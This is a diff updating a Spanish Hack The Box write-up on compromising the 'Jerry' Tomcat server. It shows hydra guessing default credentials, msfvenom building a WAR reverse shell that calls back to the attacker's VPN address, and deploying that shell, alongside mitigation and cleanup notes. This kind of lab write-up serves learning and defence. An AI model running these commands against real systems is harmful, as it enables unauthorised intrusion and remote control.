@@ -20,6 +20,8 @@ Servidor Apache Tomcat cuyo panel de gestión usa credenciales por defecto. Con 
 2. [Enumeración](#2-enumeración)
 3. [Explotación](#3-explotación)
 4. [Postexplotación](#4-postexplotación)
+5. [Mitigación](#mitigación)
+6. [Qué he aprendido](#qué-he-aprendido)
 
 ---
 
@@ -31,6 +33,8 @@ Comprobamos que la máquina está activa:
 ping -c 4 10.129.75.155
 ```
 
+> **Nota:** el `TTL=128` de la respuesta ya nos dice que el host es **Windows** (Linux suele responder con `TTL=64`). Es una primera pista del sistema operativo antes de escanear nada.
+
 ---
 
 ## 2. Enumeración
@@ -38,7 +42,8 @@ ping -c 4 10.129.75.155
 ### 2.1 Escaneo de puertos
 
 ```bash
-nmap -p- --min-rate 5000 -T4 10.129.75.155 > ~/HTB_machines/Jerry/allports
+mkdir -p ~/HTB_machines/Jerry
+nmap -p- --min-rate 5000 -T4 10.129.75.155 -oN ~/HTB_machines/Jerry/allports
 ```
 
 > **Nota:** Aunque en HTB podríamos usar `-A --script vuln` directamente, en un entorno real sería demasiado agresivo. Hacerlo por partes es mejor práctica.
@@ -62,16 +67,18 @@ Accedemos desde el navegador a `http://10.129.75.155:8080/`. Al pulsar **Manager
 | Usuario | `tomcat` |
 | Password | `s3cret` |
 
-> **Fallo crítico de configuración:** la instalación por defecto de Tomcat muestra credenciales en la página de error.
+> **Fallo crítico de configuración:** esa página `401.jsp` **no** filtra credenciales reales: muestra el *ejemplo* de la documentación de Tomcat (añadir el rol `manager-gui` a un usuario `tomcat` con contraseña `s3cret`). Por defecto, `tomcat-users.xml` no trae ningún usuario. El fallo de verdad es que el administrador copió ese ejemplo tal cual al fichero de configuración, dejando activas unas credenciales que cualquiera conoce.
 
-En un entorno real usaríamos fuerza bruta:
+En un entorno real probaríamos las credenciales por defecto de Tomcat. Para esto no se usa `rockyou`, sino una lista de pares usuario:contraseña por defecto, con hydra en modo combo (`-C`):
 
 ```bash
-hydra -l tomcat -P /usr/share/wordlists/rockyou.txt 10.129.75.155 -s 8080 http-get /manager/html
+hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt 10.129.75.155 -s 8080 http-get /manager/html
 ```
 
+> **Alternativa:** el módulo `auxiliary/scanner/http/tomcat_mgr_login` de Metasploit hace exactamente lo mismo contra el panel del manager.
+
 Una vez dentro del manager identificamos dos vectores:
-- Panel con aplicaciones desplegadas y subdominios activos.
+- Panel con los contextos / aplicaciones desplegadas (`/`, `/docs`, `/examples`, `/manager`).
 - Opción de **subir archivos WAR** → permite desplegar código Java arbitrario.
 
 ---
@@ -85,6 +92,12 @@ Un archivo **WAR (Web Application Archive)** es un paquete ZIP con una aplicaci�
 
 ### Paso 1 — Generar el WAR malicioso
 
+Antes de nada, comprobamos nuestra IP de la VPN de HTB:
+
+```bash
+ip -4 addr show tun0
+```
+
 ```bash
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.15.39 LPORT=4444 -f war -o shell.war
 ```
@@ -92,7 +105,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.15.39 LPORT=4444 -f war -o sh
 | Flag | Descripción |
 |------|-------------|
 | `-p java/jsp_shell_reverse_tcp` | Payload Java compatible con Tomcat |
-| `LHOST` | Nuestra IP de la VPN de HTB (`tun0`), **no** la IP local |
+| `LHOST` | Nuestra IP de la VPN de HTB (`tun0`), **no** la de `eth0`/`wlan0` |
 | `LPORT` | Puerto donde escucharemos |
 | `-f war` | Formato WAR |
 | `-o shell.war` | Archivo de salida |
@@ -119,7 +132,7 @@ curl http://10.129.75.155:8080/shell/
 
 ## 4. Postexplotación
 
-Jerry es una máquina **Windows**. Los comandos cambian:
+Como ya nos adelantaba el `TTL=128` del ping, estamos en **Windows**, así que a partir de la shell los comandos cambian:
 
 | Linux | Windows |
 |-------|---------|
@@ -129,11 +142,19 @@ Jerry es una máquina **Windows**. Los comandos cambian:
 
 Comprobamos privilegios:
 
+```bash
+whoami
+# PEGAR OUTPUT
+```
 
 > Tomcat en Windows suele correr con privilegios elevados. En esta máquina **no es necesario escalar privilegios**.
 
 Navegamos a las flags:
 
+```bash
+type "C:\Users\Administrator\Desktop\flags\2 for the price of 1.txt"
+# PEGAR OUTPUT
+```
 
 > Jerry tiene una particularidad: ambas flags están en un único archivo.
 
@@ -146,13 +167,17 @@ Navegamos a las flags:
 
 ---
 
-*Write-up por [ph4n3s](https://github.com/phanesopenyoureyes) — seguiré mejorando conforme aprenda más.*
-
 ## Mitigación
 
 Cambiar siempre las credenciales por defecto del panel de gestión de Tomcat y usar contraseñas robustas. Restringir el acceso a `/manager` por IP. Ejecutar Tomcat con una cuenta de servicio de privilegios mínimos, no como `SYSTEM`.
 
+Limpieza post-explotación: en un pentest real hay que hacer `undeploy` de la aplicación `/shell` desde el manager (o borrar el `.war`) una vez terminada la prueba, y dejarlo documentado para no abandonar una puerta trasera en el sistema del cliente.
+
 ## Qué he aprendido
 
 PENDIENTE
+
+---
+
+*Write-up por [ph4n3s](https://github.com/phanesopenyoureyes) — seguiré mejorando conforme aprenda más.*
 
